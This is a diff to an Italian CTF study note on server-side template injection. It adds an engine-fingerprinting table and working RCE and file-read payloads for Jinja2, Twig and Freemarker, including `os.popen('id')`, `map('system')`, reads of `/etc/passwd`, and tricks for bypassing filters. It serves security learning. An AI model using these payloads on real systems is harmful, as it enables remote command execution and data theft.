@@ -37,13 +37,61 @@ $twig->createTemplate($content)->render();
 2. **Identificazione**: `${7*7}`, `{{7*7}}`, poi `{{7*'7'}}` → `49` Twig, `7777777` Jinja2.
 3. **Exploitation**:
 
+> [!note] Fingerprint rapido — quale motore c'è sotto (manda in quest'ordine)
+> | Mandi | Se torna | Motore probabile |
+> |---|---|---|
+> | `{{7*7}}` | `49` | Jinja2, Twig, Nunjucks |
+> | `{{7*'7'}}` | `7777777` | **Jinja2** / Nunjucks (Python/JS) |
+> | `{{7*'7'}}` | `49` | **Twig** (PHP) |
+> | `${7*7}` | `49` | **Freemarker** / Velocity (Java) |
+> | `<%= 7*7 %>` | `49` | **ERB** (Ruby) |
+> | `#{7*7}` | `49` | Ruby (Slim/Pug) |
+> | `{7*7}` | `49` | Smarty (PHP) |
+> | tutti tornano letterali | — | non c'è template engine → cerca altra vuln |
+
 | Engine | Payload                                                                          |
 | ------ | -------------------------------------------------------------------------------- |
-| Jinja2 | `{{ get_flashed_messages.__globals__.__builtins__.open("/etc/passwd").read() }}` |
+| Jinja2 | `{{ lipsum.__globals__.os.popen('id').read() }}` (RCE) · file read sotto                 |
+| Twig   | `{{ ['id']\|map('system')\|join }}` · `{{ ['cat flag.txt']\|filter('system') }}` |
+| Freemarker | `<#assign x="freemarker.template.utility.Execute"?new()>${ x("id") }`        |
 | ERB    | `<%= IO.popen('ls').readlines() %>`                                              |
 | Smarty | `` {php} echo `ls`; {/php} ``                                                    |
 
 Payload: PayloadsAllTheThings.
+
+> [!tip] Jinja2 → RCE: le one-liner che provi a memoria
+> Jinja2 non ha `os` a portata: ci arrivi partendo da **un oggetto qualsiasi del contesto** e risalendo a `__globals__`. Prova queste in ordine, una basta:
+> ```jinja2
+> {{ lipsum.__globals__.os.popen('id').read() }}
+> {{ cycler.__init__.__globals__.os.popen('id').read() }}
+> {{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}
+> {{ request.application.__globals__.__builtins__.__import__('os').popen('id').read() }}
+> {{ config.__class__.__init__.__globals__['os'].popen('id').read() }}
+> ```
+> Solo **lettura file** (più silenziosa): `{{ get_flashed_messages.__globals__.__builtins__.open("/etc/passwd").read() }}`.
+>
+> **Se filtrano `.` `_` `[` `]`** (sandbox/blacklist): sostituisci l'accesso agli attributi con il filtro `attr` e le stringhe con concatenazione:
+> ```jinja2
+> {{ request|attr('application')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('os')|attr('popen')('id')|attr('read')() }}
+> {{ ()['__cl'+'ass__'] }}        {# spezzare __class__ se filtrano la parola #}
+> ```
+> `\x5f` è `_` esadecimale: aggira i filtri che cercano `__` letterale.
+
+> [!tip] Twig → PHP: come si arriva all'RCE
+> Twig **non ha** un `system()` nel linguaggio: l'RCE nasce perché alcuni filtri accettano il **nome di una funzione PHP come stringa** e la applicano. Sei tu a passargli `system` come se fosse un filtro — stesso schema di `$()` in bash: il motore ti lascia _nominare_ una funzione dell'host.
+> - **Via affidabile (ogni versione)** — `map`/`filter` applicano una callback PHP a un array:
+>   ```twig
+>   {{ ['id']|map('system')|join }}
+>   {{ ['cat flag.txt']|filter('system') }}
+>   {{ ['/etc/passwd']|map('file_get_contents')|join }}   {# legge senza RCE #}
+>   ```
+> - **Classico storico (solo Twig 1.x)** — registri una callback per i filtri sconosciuti e poi la chiami:
+>   ```twig
+>   {{ _self.env.registerUndefinedFilterCallback("system") }}{{ _self.env.getFilter("id") }}
+>   ```
+>   Da **Twig 2.x/3.x** `_self` restituisce il template, non l'`Environment`: `_self.env` non esiste più e il payload muore → usa `map`/`filter`.
+> - **Se filtrano `system`/`exec`**: prova `passthru`, `shell_exec`, `proc_open`, oppure spezza la stringa con la concatenazione `~` di Twig: `{{ ['id']|map("sys"~"tem") }}`.
+> - **Solo lettura file** (quando `system` è bloccato): `file_get_contents` via `map`/`filter` spesso passa lo stesso.
 
 > [!example] Usare il polyglot `${{<%[%'"}}%\` in una challenge (cosa vedi a schermo)
 > **Dove**: in ogni campo che riflette o elabora il tuo input (ricerca, username, parametro URL, commento). **Mandi il polyglot** e guardi la risposta:
